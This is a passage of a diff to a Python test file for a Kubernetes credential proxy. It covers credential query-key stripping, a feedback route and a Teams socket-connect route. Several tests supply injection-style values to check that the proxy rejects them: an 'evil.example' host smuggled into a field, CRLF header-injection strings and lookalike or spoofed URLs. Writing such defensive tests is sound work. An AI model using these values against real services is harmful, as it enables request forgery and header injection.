-        self.assertEqual("filter=x", strip("k%65y=a&filter=x"), "the key is compared decoded")
-
-    def test_everything_else_is_byte_for_byte(self):
-        query = "filter=metric.type%3D%22a%2Fb%22+AND+x&interval.endTime=2026-09-15T00%3A00%3A00Z&&pageSize=1000"
-        self.assertEqual(query.replace("&&", "&"), credential_proxy.strip_credential_query_keys(query))
-
-    def test_a_key_that_merely_contains_a_stripped_one_stays(self):
-        self.assertEqual(
-            "keyed=1&my_access_token=2&oauth_token_x=3",
-            credential_proxy.strip_credential_query_keys("keyed=1&my_access_token=2&oauth_token_x=3"),
-        )
-
-    def test_a_key_is_removed_in_any_letter_case(self):
-        strip = credential_proxy.strip_credential_query_keys
-        for key in (
-            "KEY", "Key", "kEy", "ACCESS_TOKEN", "Access_Token", "OAUTH_TOKEN", "OAuth_Token", "BEARER_TOKEN",
-            "Bearer_Token", "K%45Y", "%4Bey",
-        ):
-            with self.subTest(key=key):
-                self.assertEqual("filter=x", strip(f"filter=x&{key}=a"))
-                self.assertEqual("filter=x", strip(f"{key}=a&filter=x"))
-                self.assertEqual("filter=x", strip(f"filter=x&{key}"))
-
-    def test_a_key_after_a_semicolon_is_removed(self):
-        # A front end that takes `;` as a separator must not see a key that the
-        # strip did not see. The pieces that stay keep their own separator.
-        strip = credential_proxy.strip_credential_query_keys
-        for key in ("key", "access_token", "oauth_token", "bearer_token", "KEY", "Access_Token", "k%65y"):
-            with self.subTest(key=key):
-                self.assertEqual("filter=x", strip(f"filter=x;{key}=a"))
-                self.assertEqual("filter=x", strip(f"filter=x;{key}"))
-                self.assertEqual("filter=x;pageSize=5", strip(f"filter=x;{key}=a;pageSize=5"))
-                self.assertEqual("filter=x&pageSize=5", strip(f"filter=x;{key}=a&pageSize=5"))
-                self.assertEqual("filter=x;", strip(f"filter=x;{key}=a;"))
-                self.assertEqual("pageSize=5", strip(f";{key}=a&pageSize=5"))
-                self.assertEqual("", strip(f";{key}=a"))
-
-    def test_only_a_piece_with_a_stripped_key_goes(self):
-        # Also when the stripped key is the first piece of its `&` pair: the
-        # pieces behind it stay, with their `;` between them.
-        strip = credential_proxy.strip_credential_query_keys
-        self.assertEqual("filter=x&pageSize=5", strip("key=a;filter=x&pageSize=5"))
-        self.assertEqual("filter=x;view=FULL&pageSize=5", strip("KEY;filter=x;view=FULL&pageSize=5"))
-        self.assertEqual(";filter=x", strip("key=a;;filter=x"))
-
-    def test_no_piece_of_the_result_has_a_stripped_key_and_no_piece_is_new(self):
-        # Each query of up to five of these tokens. The result has no piece
-        # with a stripped key; each piece of it is a piece of the query, in
-        # the same order; and a second strip changes nothing.
-        strip = credential_proxy.strip_credential_query_keys
-        stripped_keys = credential_proxy.API_RELAY_STRIPPED_QUERY_KEYS
-
-        def pieces(query):
-            return re.split("[&;]", query) if query else []
-
-        def has_stripped_key(piece):
-            return urllib.parse.unquote_plus(piece.partition("=")[0]).lower() in stripped_keys
-
-        for length in range(6):
-            for tokens in itertools.product(("key", "KEY", "k%65y", "a", "=", "&", ";", "%3B"), repeat=length):
-                query = "".join(tokens)
-                result = strip(query)
-                wrong = None
-                if any(has_stripped_key(piece) for piece in pieces(result)):
-                    wrong = "a piece of the result has a stripped key"
-                elif strip(result) != result:
-                    wrong = "a second strip changes the result"
-                else:
-                    left = iter(pieces(query))
-                    if not all(piece in left for piece in pieces(result)):
-                        wrong = "a piece of the result is not a piece of the query, in order"
-                    elif not any(has_stripped_key(piece) for piece in pieces(query)) and "&&" not in f"&{query}&":
-                        if result != query:
-                            wrong = "a query with no stripped key is not forwarded as written"
-                if wrong:
-                    self.fail(f"{wrong}: {query!r} gives {result!r}")
-
-    def test_a_value_with_a_raw_semicolon_and_then_a_stripped_key_is_cut_there(self):
-        # The cost of reading `;` as a separator: a front end that does not
-        # split at `;` gets a shorter value. A read that needs the value
-        # encodes the `;`, and then it stays.
-        strip = credential_proxy.strip_credential_query_keys
-        self.assertEqual("pageToken=abc", strip("pageToken=abc;key=def"))
-        self.assertEqual("pageToken=abc%3Bkey=def", strip("pageToken=abc%3Bkey=def"))
-
-    def test_a_semicolon_with_no_stripped_key_behind_it_is_byte_for_byte(self):
-        for query in (
-            "filter=a;b", "filter=a;;b=1;", ";a=1", "a=1;", "filter=x;keyed=1;my_access_token=2",
-            # An encoded `;` is a part of the value, not a separator.
-            "a=1%3Bkey=2", "a=1%3BKEY%3D2",
-        ):
-            with self.subTest(query=query):
-                self.assertEqual(query, credential_proxy.strip_credential_query_keys(query))
-
-
 class KubeProxyClientTest(unittest.TestCase):
     """Tests for kubeconfig rewriting and context registration with k8s-api-proxy."""
 
@@ -23319,127 +13122,6 @@ class KubeProxyClientTest(unittest.TestCase):
                     per_cluster.read_text(encoding="utf-8")
                 ),
             )
-
-
-class FeedbackRouteTest(_ExecRouteServer):
-    """`POST /v1/feedback/submit`: the sandbox's one way to file a kube-agents report.
-
-    The verb lives on the broker because the shell sandbox's NetworkPolicy
-    reaches DNS and the broker only; feedback_broker.py owns the wire path and
-    test_feedback_broker.py its behaviour. These tests hold the route: who may
-    call it, how a refusal and an answer travel, and that a malformed body is a
-    400 rather than a traceback.
-    """
-
-    GOOD_PAYLOAD = {
-        "title": "credential proxy dies silently",
-        "kind": "Bug",
-        "happened": "the sidecar crash-loops and nothing surfaces it",
-        "user_confirmed": True,
-    }
-
-    def post_as(self, role, body, raw=False):
-        principal = credential_proxy.Principal(
-            workload="system:serviceaccount:ns:platform-agent-shell", uid="u", groups=(), role=role
-        )
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}{feedback_broker.ROUTE}",
-            data=body if raw else json.dumps(body).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        # The authenticator rather than _authenticated: the route-role gate
-        # (403) runs inside _authenticated, and this class tests that gate.
-        authenticator = mock.Mock()
-        authenticator.authenticate.return_value = principal
-        with mock.patch.object(CredentialProxyHandler, "authenticator", authenticator):
-            try:
-                with urllib.request.urlopen(request) as response:
-                    return response.status, json.loads(response.read())
-            except urllib.error.HTTPError as error:
-                with error:
-                    return error.code, json.loads(error.read())
-
-    def test_only_the_shell_role_reaches_the_route(self):
-        with mock.patch.object(feedback_broker, "submit") as submit:
-            for role in (credential_proxy.CALLER_ROLE_SESSION, credential_proxy.CALLER_ROLE_CHAT):
-                status, _ = self.post_as(role, self.GOOD_PAYLOAD)
-                self.assertEqual(status, 403, role)
-            submit.assert_not_called()
-
-    def test_a_blocked_payload_is_400_with_the_reason_and_links(self):
-        status, body = self.post_as(
-            credential_proxy.CALLER_ROLE_SHELL, {**self.GOOD_PAYLOAD, "user_confirmed": False}
-        )
-        self.assertEqual((status, body["status"]), (400, "BLOCKED"))
-        self.assertIn("user_confirmed", body["reason"])
-        self.assertEqual(body["fallback"]["form"], feedback_broker.SHORT_LINK)
-
-    def test_a_submission_answers_200_with_the_brokers_object(self):
-        answer = {
-            "status": "SUBMITTED",
-            "issue_url": "https://github.com/gke-labs/kube-agents/issues/1",
-            "fallback": feedback_broker.FALLBACK,
-        }
-        with mock.patch.object(feedback_broker, "submit", return_value=answer) as submit:
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, self.GOOD_PAYLOAD)
-        self.assertEqual((status, body), (200, answer))
-        self.assertEqual(submit.call_args.args[0]["title"], self.GOOD_PAYLOAD["title"])
-
-    def test_an_unreachable_form_is_400_blocked_not_a_traceback(self):
-        with mock.patch.object(
-            feedback_broker, "submit", side_effect=feedback_broker.Blocked("could not reach the feedback form (x)")
-        ):
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, self.GOOD_PAYLOAD)
-        self.assertEqual((status, body["status"]), (400, "BLOCKED"))
-        self.assertIn("could not reach", body["reason"])
-
-    def test_a_full_broker_answers_503_busy_not_a_dropped_connection(self):
-        busy = credential_proxy.CommandSlotUnavailable("every slot is taken")
-        with mock.patch.object(CredentialProxyHandler, "_request_slot", side_effect=busy):
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, self.GOOD_PAYLOAD)
-        self.assertEqual(status, 503)
-        self.assertIn("error", body)
-
-    def test_an_unexpected_broker_error_is_400_blocked(self):
-        with mock.patch.object(feedback_broker, "submit", side_effect=IndexError("list index out of range")):
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, self.GOOD_PAYLOAD)
-        self.assertEqual((status, body["status"]), (400, "BLOCKED"))
-        self.assertEqual(body["fallback"], feedback_broker.FALLBACK)
-
-    def test_the_title_is_redacted_before_it_is_logged(self):
-        token = "ghp_" + "a" * 36
-        payload = {**self.GOOD_PAYLOAD, "title": token + " leaked in the relay log"}
-        with self.assertLogs("credential-proxy", level="INFO") as logs:
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, payload)
-        self.assertEqual((status, body["status"]), (400, "BLOCKED"))
-        self.assertFalse(any(token in line for line in logs.output), "the token reached the log")
-        self.assertTrue(any("feedback submit" in line for line in logs.output))
-
-    def test_the_audit_record_names_the_tier_and_the_interactive_class(self):
-        with self.assertLogs("credential-proxy", level="INFO") as logs:
-            self.post_as(credential_proxy.CALLER_ROLE_SHELL, {**self.GOOD_PAYLOAD, "user_confirmed": False})
-        audits = [record.audit for record in logs.records if hasattr(record, "audit")]
-        self.assertTrue(audits)
-        for audit in audits:
-            self.assertEqual(
-                (audit["event_type"], audit["broker_tier"], audit["class"]),
-                ("tool_execution_audit", "stateful", "interactive"),
-            )
-
-    def test_a_refusal_reason_is_redacted_before_it_is_logged(self):
-        token = "ghp_" + "b" * 36
-        payload = {**self.GOOD_PAYLOAD, "kind": token}
-        with self.assertLogs("credential-proxy", level="INFO") as logs:
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, payload)
-        self.assertEqual((status, body["status"]), (400, "BLOCKED"))
-        self.assertFalse(any(token in line for line in logs.output), "the token reached the log")
-        self.assertNotIn(token, body["reason"])
-
-    def test_a_non_json_body_is_400(self):
-        status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL, b"not json", raw=True)
-        self.assertEqual(status, 400)
-        self.assertIn("error", body)
 
 
 class GitAllowProtocolForHttpForgeTest(unittest.TestCase):
@@ -23948,6 +13630,571 @@ class ScopeExecRouteTest(unittest.TestCase):
         self.assertEqual("CREDENTIAL_PROXY_BUSY", body["code"])
         self.assertEqual(credential_proxy.ADMISSION_BOUND_SCOPE, body["bound"])
         self.assertFalse(self.calls.exists())
+
+
+class TeamsSocketConnectTest(unittest.TestCase):
+    """POST /v1/chat/teams/socket: the socket-mode connect call the broker makes
+    under the bot's token, and the four fields it hands back."""
+
+    BOT_TOKEN = "bot-framework-token-0123456789"
+    SOCKET_TOKEN = "one-socket-access-token-abcdef"
+    SOCKET_QUERY = "hub=teams&asrs_request_id=req-query-marker"
+    SOCKET_URL = "https://kube-amer.service.signalr.net/client/?" + SOCKET_QUERY
+    CONNECTION_ID = "h5Kq_3x-AbCdEfGhIjKlMn"
+
+    def _relay(self):
+        relay = TeamsRelay(app_id="app-id-123", app_password="app-password-zyx", tenant_id="tenant-1")
+        relay._token = self.BOT_TOKEN
+        relay._token_expires_at = time.time() + 3600
+        return relay
+
+    def _answer(self, **changes):
+        answer = {
+            "url": self.SOCKET_URL,
+            "accessToken": self.SOCKET_TOKEN,
+            "expiresIn": 600,
+            "protocolVersion": 1,
+        }
+        answer.update(changes)
+        return answer
+
+    @staticmethod
+    def _response(answer):
+        raw = answer if isinstance(answer, bytes) else json.dumps(answer).encode("utf-8")
+        resp = mock.MagicMock()
+        resp.read.return_value = raw
+        resp.__enter__.return_value = resp
+        return resp
+
+    def _http_error(self, status, body=b"", headers=None):
+        raw = body if isinstance(body, bytes) else json.dumps(body).encode("utf-8")
+        return urllib.error.HTTPError(
+            "https://amer.botapi.skype.com/v3/websockets/connect", status, "x", headers or {}, io.BytesIO(raw)
+        )
+
+    def _post(self, body, *, relay="default", opener=None, raw=None):
+        """Serve one request through the Teams POST handler with the opener
+        stubbed; returns (status, payload, headers, log lines, opener mock)."""
+        handler = CredentialProxyHandler.__new__(CredentialProxyHandler)
+        handler.path = credential_proxy.TEAMS_SOCKET_ROUTE
+        handler.command = "POST"
+        data = raw if raw is not None else json.dumps(body).encode("utf-8")
+        handler.headers = {"Content-Length": str(len(data))}
+        handler.rfile = io.BytesIO(data)
+        handler.max_request_bytes = 65536
+        handler.teams_relay = self._relay() if relay == "default" else relay
+        captured = {}
+        handler._json = lambda status, payload, headers=None: captured.update(
+            status=status, payload=payload, headers=headers
+        )
+        if opener is None:
+            opener = {"return_value": self._response(self._answer())}
+        with (
+            mock.patch.object(credential_proxy._TEAMS_OPENER, "open", **opener) as opened,
+            self.assertLogs("credential-proxy", level="INFO") as logs,
+        ):
+            # A line of the test's own, so a path that logs nothing still leaves the block.
+            credential_proxy.LOGGER.info("socket test request")
+            handler._handle_teams_post()
+        lines = [line for line in logs.output if "socket test request" not in line]
+        return captured["status"], captured["payload"], captured["headers"], lines, opened
+
+    def _assert_nothing_leaks(self, payload, headers, lines):
+        """No response body, response header or log line carries the bot's
+        token, the socket's access token or the socket URL's query."""
+        for text in (json.dumps(payload), json.dumps(headers), "\n".join(lines)):
+            self.assertNotIn(self.BOT_TOKEN, text)
+            self.assertNotIn("app-password-zyx", text)
+            self.assertNotIn(self.SOCKET_QUERY, text)
+            self.assertNotIn("req-query-marker", text)
+        for text in (json.dumps(headers), "\n".join(lines)):
+            self.assertNotIn(self.SOCKET_TOKEN, text)
+
+    def test_teams_socket_success_answers_the_four_fields_and_nothing_else(self):
+        extra = self._answer(negotiateVersion=1, botKey="app-id-123", debug={"accessToken": "second-token"})
+        status, payload, headers, lines, _ = self._post(
+            {"geo": "amer"}, opener={"return_value": self._response(extra)}
+        )
+        self.assertEqual(HTTPStatus.OK, status)
+        self.assertEqual(
+            {"url": self.SOCKET_URL, "accessToken": self.SOCKET_TOKEN, "expiresIn": 600, "protocolVersion": 1},
+            payload,
+        )
+        self.assertIsNone(headers)
+        self.assertEqual(1, len(lines), lines)
+        self.assertIn("geo=amer", lines[0])
+        self.assertIn("outcome=connected", lines[0])
+        self._assert_nothing_leaks({}, headers, lines)
+
+    def test_teams_socket_protocol_version_reads_null_when_microsoft_sends_none(self):
+        answer = self._answer()
+        del answer["protocolVersion"]
+        for upstream in (answer, self._answer(protocolVersion=None)):
+            status, payload, _, _, _ = self._post({"geo": "emea"}, opener={"return_value": self._response(upstream)})
+            self.assertEqual(HTTPStatus.OK, status)
+            self.assertEqual({"url", "accessToken", "expiresIn", "protocolVersion"}, set(payload))
+            self.assertIsNone(payload["protocolVersion"])
+        status, payload, _, _, _ = self._post(
+            {"geo": "emea"}, opener={"return_value": self._response(self._answer(protocolVersion="1.0", expiresIn=599.5))}
+        )
+        self.assertEqual((HTTPStatus.OK, "1.0", 599.5), (status, payload["protocolVersion"], payload["expiresIn"]))
+
+    def test_teams_socket_upstream_request_is_a_bodyless_post_with_the_bot_token(self):
+        for geo in credential_proxy.TEAMS_SOCKET_GEOS:
+            with self.subTest(geo=geo):
+                status, _, _, _, opened = self._post({"geo": geo})
+                self.assertEqual(HTTPStatus.OK, status)
+                opened.assert_called_once()
+                request = opened.call_args.args[0]
+                self.assertEqual(f"https://{geo}.botapi.skype.com/v3/websockets/connect", request.full_url)
+                self.assertEqual("POST", request.get_method())
+                self.assertIsNone(request.data)
+                self.assertEqual(
+                    {"Authorization": f"Bearer {self.BOT_TOKEN}", "Content-length": "0"},
+                    dict(request.header_items()),
+                )
+                self.assertEqual(
+                    credential_proxy.TEAMS_SOCKET_CONNECT_TIMEOUT_SECONDS, opened.call_args.kwargs["timeout"]
+                )
+        self.assertEqual(("amer", "emea", "apac"), credential_proxy.TEAMS_SOCKET_GEOS)
+        # The connect host is not a service URL the relay accepts for activities.
+        self.assertEqual(
+            ("smba.trafficmanager.net", "api.botframework.com"), credential_proxy.TEAMS_TRUSTED_SERVICE_HOSTS
+        )
+        self.assertFalse(credential_proxy.is_trusted_teams_service_url("https://amer.botapi.skype.com/"))
+
+    def test_teams_socket_replaces_goes_upstream_as_its_header(self):
+        status, _, _, lines, opened = self._post({"geo": "apac", "replaces": self.CONNECTION_ID})
+        self.assertEqual(HTTPStatus.OK, status)
+        request = opened.call_args.args[0]
+        self.assertEqual(
+            {
+                "Authorization": f"Bearer {self.BOT_TOKEN}",
+                "Content-length": "0",
+                "X-ms-socket-replaces-connection-id": self.CONNECTION_ID,
+            },
+            dict(request.header_items()),
+        )
+        self.assertEqual("x-ms-socket-replaces-connection-id", credential_proxy.TEAMS_SOCKET_REPLACES_HEADER)
+        self.assertIn("replacing=True", lines[0])
+        longest = "a" * credential_proxy.TEAMS_SOCKET_REPLACES_MAX_CHARS
+        status, _, _, _, opened = self._post({"geo": "apac", "replaces": longest})
+        self.assertEqual(HTTPStatus.OK, status)
+        self.assertEqual(longest, opened.call_args.args[0].get_header("X-ms-socket-replaces-connection-id"))
+
+    def test_teams_socket_refuses_a_bad_request_before_any_upstream_call(self):
+        too_long = "a" * (credential_proxy.TEAMS_SOCKET_REPLACES_MAX_CHARS + 1)
+        bodies = (
+            # geo
+            {},
+            {"geo": ""},
+            {"geo": "AMER"},
+            {"geo": "amer "},
+            {"geo": "us"},
+            {"geo": "amer.evil.example/x?"},
+            {"geo": "amer\n"},
+            {"geo": None},
+            {"geo": 1},
+            {"geo": ["amer"]},
+            {"geo": {"name": "amer"}},
+            # replaces
+            {"geo": "amer", "replaces": ""},
+            {"geo": "amer", "replaces": None},
+            {"geo": "amer", "replaces": 7},
+            {"geo": "amer", "replaces": ["abc"]},
+            {"geo": "amer", "replaces": too_long},
+            {"geo": "amer", "replaces": "abc def"},
+            {"geo": "amer", "replaces": "abc\r\nx-injected: 1"},
+            {"geo": "amer", "replaces": "abc\n"},
+            {"geo": "amer", "replaces": "abc=="},
+            {"geo": "amer", "replaces": "abc/def"},
+            {"geo": "amer", "replaces": "abc.def"},
+            {"geo": "amer", "replaces": "abé"},
+            # any other key
+            {"geo": "amer", "url": "https://example.com/"},
+            {"geo": "amer", "serviceUrl": "https://smba.trafficmanager.net/teams/"},
+            {"geo": "amer", "replaces": self.CONNECTION_ID, "extra": True},
+        )
+        for body in bodies:
+            with self.subTest(body=body):
+                status, payload, headers, lines, opened = self._post(body)
+                self.assertEqual(HTTPStatus.BAD_REQUEST, status)
+                self.assertEqual({"error"}, set(payload))
+                opened.assert_not_called()
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("outcome=bad_request", lines[0])
+                self.assertNotIn("evil.example", lines[0])
+                self.assertNotIn("x-injected", lines[0])
+                self._assert_nothing_leaks(payload, headers, lines)
+        # A body that is not a JSON object, or not JSON, or absent.
+        for raw in (b'["amer"]', b'"amer"', b"null", b"geo=amer", b""):
+            with self.subTest(raw=raw):
+                status, payload, _, lines, opened = self._post(None, raw=raw)
+                self.assertEqual(HTTPStatus.BAD_REQUEST, status)
+                self.assertEqual({"error"}, set(payload))
+                opened.assert_not_called()
+                self.assertIn("outcome=bad_request", lines[0])
+
+    def test_teams_socket_malformed_upstream_answer_is_a_502_that_echoes_nothing(self):
+        token = self.SOCKET_TOKEN
+        no_url = self._answer()
+        del no_url["url"]
+        no_token = self._answer()
+        del no_token["accessToken"]
+        no_expiry = self._answer()
+        del no_expiry["expiresIn"]
+        answers = (
+            # not an object
+            b"not json",
+            b"",
+            b"\xff\xfe",
+            json.dumps([self._answer()]).encode(),
+            json.dumps(token).encode(),
+            b"null",
+            # url
+            no_url,
+            self._answer(url=None),
+            self._answer(url=""),
+            self._answer(url=["https://kube.service.signalr.net/"]),
+            self._answer(url="http://kube.service.signalr.net/client/?t=req-query-marker"),
+            self._answer(url="wss://kube.service.signalr.net/client/"),
+            self._answer(url="//kube.service.signalr.net/client/"),
+            self._answer(url="kube.service.signalr.net/client/"),
+            self._answer(url="https://user@kube.service.signalr.net/client/"),
+            self._answer(url="https://user:pass@kube.service.signalr.net/client/"),
+            self._answer(url="https://@kube.service.signalr.net/client/"),
+            self._answer(url="https://evilservice.signalr.net.example.com/client/"),
+            self._answer(url="https://kube.service.signalr.net.example.com/client/"),
+            self._answer(url="https://xservice.signalr.net/client/"),
+            self._answer(url="https://signalr.net/client/"),
+            self._answer(url="https://example.com/service.signalr.net/"),
+            self._answer(url="https://example.com/?h=.service.signalr.net"),
+            self._answer(url="https://example.com/#.service.signalr.net"),
+            self._answer(url="https://example.com\\@kube.service.signalr.net/"),
+            self._answer(url="https://kube.service.signalr.net\\@example.com/"),
+            self._answer(url="https://kube.service.signalr.net:port/client/"),
+            self._answer(url="https://kube.service.signalr.net./client/"),
+            self._answer(url="https://kube.service.signalr.net/client/ x"),
+            self._answer(url="https://kube.service.signalr.net/\nclient/"),
+            self._answer(url=" https://kube.service.signalr.net/client/"),
+            self._answer(url="https://[::1%25.service.signalr.net]:8443/"),
+            self._answer(url="https://[fe80::1%25x.service.signalr.net]/client/"),
+            self._answer(url="https://[::1]/client/"),
+            self._answer(url="https://[v1.service.signalr.net]/client/"),
+            # accessToken
+            no_token,
+            self._answer(accessToken=""),
+            self._answer(accessToken=None),
+            self._answer(accessToken=12345),
+            self._answer(accessToken=[token]),
+            # expiresIn
+            no_expiry,
+            self._answer(expiresIn=0),
+            self._answer(expiresIn=-1),
+            self._answer(expiresIn=-0.5),
+            self._answer(expiresIn="600"),
+            self._answer(expiresIn=None),
+            self._answer(expiresIn=True),
+            self._answer(expiresIn=[600]),
+            json.dumps(self._answer()).replace("600", "NaN").encode(),
+            json.dumps(self._answer()).replace("600", "Infinity").encode(),
+            # protocolVersion
+            self._answer(protocolVersion={"major": 1}),
+            self._answer(protocolVersion=[1]),
+            self._answer(protocolVersion=True),
+            self._answer(protocolVersion=1.5),
+            self._answer(protocolVersion="v" * (credential_proxy.TEAMS_SOCKET_PROTOCOL_VERSION_MAX_CHARS + 1)),
+            # over the read bound
+            json.dumps(self._answer(padding="p" * credential_proxy.TEAMS_SOCKET_ANSWER_MAX_BYTES)).encode(),
+        )
+        for answer in answers:
+            with self.subTest(answer=answer):
+                status, payload, headers, lines, _ = self._post(
+                    {"geo": "amer"}, opener={"return_value": self._response(answer)}
+                )
+                self.assertEqual(HTTPStatus.BAD_GATEWAY, status)
+                self.assertEqual({"error": "Teams socket connect answer is malformed"}, payload)
+                self.assertIsNone(headers)
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("geo=amer", lines[0])
+                self.assertIn("outcome=malformed_answer", lines[0])
+                self.assertNotIn("signalr", "\n".join(lines))
+                self.assertNotIn(token, json.dumps(payload))
+                self._assert_nothing_leaks(payload, headers, lines)
+
+    def test_teams_socket_url_host_is_azure_signalr_or_a_name_under_it(self):
+        for url in (
+            "https://service.signalr.net/",
+            "https://kube-amer.service.signalr.net/client/?hub=x",
+            "https://a.b.service.signalr.net:443/client/",
+            "https://KUBE.Service.SignalR.Net/client/",
+        ):
+            with self.subTest(url=url):
+                self.assertTrue(credential_proxy.is_teams_socket_url(url))
+                status, payload, _, _, _ = self._post(
+                    {"geo": "amer"}, opener={"return_value": self._response(self._answer(url=url))}
+                )
+                self.assertEqual((HTTPStatus.OK, url), (status, payload["url"]))
+
+    def test_the_broker_and_the_receiver_agree_on_the_geos_and_the_socket_host(self):
+        signalr_go = (_REPO_ROOT / "a2a" / "teamsinbound" / "signalr.go").read_text(encoding="utf-8")
+        socket_go = (_REPO_ROOT / "a2a" / "teamsinbound" / "socket.go").read_text(encoding="utf-8")
+        self.assertRegex(
+            signalr_go,
+            rf'\bsocketHostSuffix\s*=\s*"{re.escape(credential_proxy.TEAMS_SOCKET_SIGNALR_HOST)}"',
+        )
+        self.assertRegex(
+            signalr_go,
+            rf'\bsocketHostRefusedChars\s*=\s*"{re.escape(credential_proxy.TEAMS_SOCKET_HOST_REFUSED_CHARS)}"',
+        )
+        self.assertRegex(
+            signalr_go,
+            rf'\bsocketHostIPLiteralPrefix\s*=\s*"{re.escape(credential_proxy.TEAMS_SOCKET_HOST_IP_LITERAL_PREFIX)}"',
+        )
+        geos = re.search(r"\bsocketGeos\s*=\s*\[\]string\{([^}]*)\}", socket_go)
+        self.assertIsNotNone(geos, "socket.go no longer declares socketGeos as a string slice literal")
+        self.assertEqual(credential_proxy.TEAMS_SOCKET_GEOS, tuple(re.findall(r'"([^"]*)"', geos.group(1))))
+
+    def test_teams_socket_refusal_carries_microsofts_message(self):
+        said = "Socket mode is not enabled for this bot."
+        for upstream_status in (401, 403):
+            for body in (
+                {"error": {"code": "Forbidden", "message": said}},
+                {"message": said},
+                {"error": said},
+                said,
+            ):
+                with self.subTest(status=upstream_status, body=body):
+                    status, payload, headers, lines, _ = self._post(
+                        {"geo": "emea"}, opener={"side_effect": self._http_error(upstream_status, body)}
+                    )
+                    self.assertEqual(upstream_status, int(status))
+                    self.assertEqual(
+                        {
+                            "error": "Teams socket connect refused",
+                            "teams": {"status": upstream_status, "message": said},
+                        },
+                        payload,
+                    )
+                    self.assertIsNone(headers)
+                    self.assertEqual(1, len(lines), lines)
+                    self.assertIn("geo=emea", lines[0])
+                    self.assertIn("outcome=refused", lines[0])
+                    self.assertIn(said, lines[0])
+                    self._assert_nothing_leaks(payload, headers, lines)
+
+    def test_teams_socket_refusal_message_is_plain_bounded_and_redacted(self):
+        # Not a plain string, or no body: the status alone.
+        for body in (b"", b"<html>no</html>", {"error": {"message": {"nested": "x"}}}, {"error": {"message": 5}}, [1], {"message": "  "}):
+            with self.subTest(body=body):
+                status, payload, _, _, _ = self._post(
+                    {"geo": "amer"}, opener={"side_effect": self._http_error(403, body)}
+                )
+                self.assertEqual(HTTPStatus.FORBIDDEN, status)
+                self.assertEqual({"error": "Teams socket connect refused", "teams": {"status": 403}}, payload)
+        # Bounded, and stripped of control characters.
+        long_text = "refused\r\nforged line " + "m" * 1000
+        status, payload, _, lines, _ = self._post(
+            {"geo": "amer"}, opener={"side_effect": self._http_error(403, {"error": {"message": long_text}})}
+        )
+        message = payload["teams"]["message"]
+        self.assertEqual(credential_proxy.TEAMS_UPSTREAM_MESSAGE_MAX_CHARS, len(message))
+        self.assertTrue(message.startswith("refusedforged line mmm"), message)
+        self.assertEqual(1, len(lines), lines)
+        # Redacted before it is cut, so no part of a credential's shape survives.
+        github_token = "ghp_" + "a" * 36
+        status, payload, _, _, _ = self._post(
+            {"geo": "amer"},
+            opener={"side_effect": self._http_error(401, {"error": {"message": f"token {github_token} rejected"}})},
+        )
+        self.assertEqual("token [REDACTED] rejected", payload["teams"]["message"])
+        for said in (f"token {github_token} rejected", "x" * 240 + " " + github_token):
+            status, payload, headers, lines, _ = self._post(
+                {"geo": "amer"}, opener={"side_effect": self._http_error(401, {"error": {"message": said}})}
+            )
+            self.assertEqual(HTTPStatus.UNAUTHORIZED, status)
+            self.assertNotIn("ghp_", payload["teams"]["message"])
+            for text in (json.dumps(payload), "\n".join(lines)):
+                self.assertNotIn(github_token, text)
+                self.assertNotIn("ghp_aaaa", text)
+
+    def test_teams_socket_rate_limit_passes_a_numeric_retry_after_through(self):
+        for sent, want in (
+            ("17", {"Retry-After": "17"}),
+            (" 5 ", {"Retry-After": "5"}),
+            ("0", {"Retry-After": "0"}),
+            (None, None),
+            ("", None),
+            ("Wed, 21 Oct 2026 07:28:00 GMT", None),
+            ("1.5", None),
+            ("-3", None),
+            ("17\r\nx-injected: 1", None),
+            ("9" * 7, None),
+        ):
+            with self.subTest(sent=sent):
+                upstream_headers = {} if sent is None else {"Retry-After": sent}
+                status, payload, headers, lines, _ = self._post(
+                    {"geo": "apac"},
+                    opener={"side_effect": self._http_error(429, {"error": {"message": "slow down"}}, upstream_headers)},
+                )
+                self.assertEqual(HTTPStatus.TOO_MANY_REQUESTS, status)
+                self.assertEqual({"error": "Teams socket connect rate limited", "teams": {"status": 429}}, payload)
+                self.assertEqual(want, headers)
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("outcome=rate_limited", lines[0])
+        # A real header object, as urllib hands one over.
+        message = http.client.HTTPMessage()
+        message["Retry-After"] = "30"
+        status, _, headers, _, _ = self._post({"geo": "apac"}, opener={"side_effect": self._http_error(429, b"", message)})
+        self.assertEqual((HTTPStatus.TOO_MANY_REQUESTS, {"Retry-After": "30"}), (status, headers))
+
+    def test_teams_socket_upstream_503_and_transport_errors_answer_503(self):
+        status, payload, headers, lines, _ = self._post(
+            {"geo": "amer"}, opener={"side_effect": self._http_error(503, {"error": {"message": "busy"}}, {"Retry-After": "9"})}
+        )
+        self.assertEqual(HTTPStatus.SERVICE_UNAVAILABLE, status)
+        self.assertEqual({"error": "Teams socket connect unavailable", "teams": {"status": 503}}, payload)
+        self.assertIsNone(headers)
+        self.assertIn("outcome=unavailable", lines[0])
+        for fault in (
+            urllib.error.URLError("name or service not known"),
+            TimeoutError("timed out"),
+            socket.timeout("timed out"),
+            ConnectionResetError("reset"),
+            ConnectionRefusedError("refused"),
+            ssl.SSLError("handshake"),
+            http.client.RemoteDisconnected("closed"),
+            http.client.IncompleteRead(b""),
+        ):
+            with self.subTest(fault=type(fault).__name__):
+                status, payload, headers, lines, _ = self._post({"geo": "amer"}, opener={"side_effect": fault})
+                self.assertEqual(HTTPStatus.SERVICE_UNAVAILABLE, status)
+                self.assertEqual({"error": "Teams socket connect unavailable"}, payload)
+                self.assertIsNone(headers)
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("geo=amer", lines[0])
+                self.assertIn("outcome=unavailable", lines[0])
+                self._assert_nothing_leaks(payload, headers, lines)
+
+    def test_teams_socket_any_other_upstream_failure_answers_502(self):
+        leaky = {"error": {"message": f"echo {self.BOT_TOKEN} {self.SOCKET_QUERY}"}, "accessToken": self.SOCKET_TOKEN}
